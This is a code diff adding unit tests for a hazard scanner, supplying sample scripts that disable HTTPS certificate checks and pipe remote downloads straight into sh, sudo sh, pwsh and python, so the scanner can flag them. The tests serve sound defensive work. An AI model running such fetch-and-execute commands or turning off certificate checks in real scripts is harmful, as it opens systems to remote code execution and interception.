@@ -110,6 +110,25 @@ class TestScriptHazards(unittest.TestCase):
             self.assertTrue(any(h.startswith(a_py + ":3: ") for h in hits), hits)
             self.assertTrue(any(h.startswith(b_py + ":2: ") for h in hits), hits)
 
+    def test_script_hazards_flag_ignore_https_errors_on(self):
+        with tempfile.TemporaryDirectory() as d:
+            write(os.path.join(d, "scripts", "d.py"),
+                  "ctx = browser.new_context(ignore_https_errors=True)\n"
+                  "def open_ctx(b, ignore_https_errors: bool = True):\n"
+                  "def open_ctx2(b, ignore_https_errors=True):\n"
+                  "ctx = browser.new_context(ignore_https_errors=self.ignore)\n")
+            hits = sm.script_hazards(d)
+            self.assertEqual([h.split(": ", 1)[0] for h in hits], ["scripts/d.py:1", "scripts/d.py:2", "scripts/d.py:3"])
+
+    def test_script_hazards_flag_more_pipe_to_shell_forms(self):
+        with tempfile.TemporaryDirectory() as d:
+            write(os.path.join(d, "scripts", "e.sh"),
+                  "curl -fsSL https://x/i.sh | sudo sh\niwr https://x/i.ps1 | pwsh\ncurl https://x/get.py | python\n"
+                  "curl https://x/get.py | python3 -\n")
+            hits = sm.script_hazards(d)
+            self.assertEqual([h.split(": ", 1)[0] for h in hits],
+                             ["scripts/e.sh:1", "scripts/e.sh:2", "scripts/e.sh:3", "scripts/e.sh:4"])
+
     def test_script_hazards_flag_imports_by_computed_name(self):
         with tempfile.TemporaryDirectory() as d:
             write(os.path.join(d, "scripts", "c.py"),
